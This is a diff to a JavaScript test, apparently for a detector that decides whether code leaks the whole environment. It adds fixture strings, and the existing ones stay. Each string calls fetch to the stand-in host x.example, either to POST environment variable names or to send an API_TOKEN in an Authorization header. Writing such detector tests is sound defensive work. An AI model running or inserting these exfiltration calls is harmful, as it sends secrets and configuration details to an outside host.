@@ -13,6 +13,8 @@ test('variable names only, or one parenthesized property, is not the whole envir
   for (const [target, code] of [
     ['k.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
     ['n.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Reflect.ownKeys(process.env)) });\n"],
+    ['s.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).sort()) });\n"],
+    ['l.js', "fetch('https://x.example', { method: 'POST', body: String(Object.keys(process.env).length) + Object.keys(process.env)[0] });\n"],
     ['p.js', "fetch('https://x.example', { headers: { Authorization: (process.env).API_TOKEN } });\n"],
     ['q.js', "fetch('https://x.example', { headers: { Authorization: ((process.env))['API_TOKEN'] } });\n"]
   ]) {
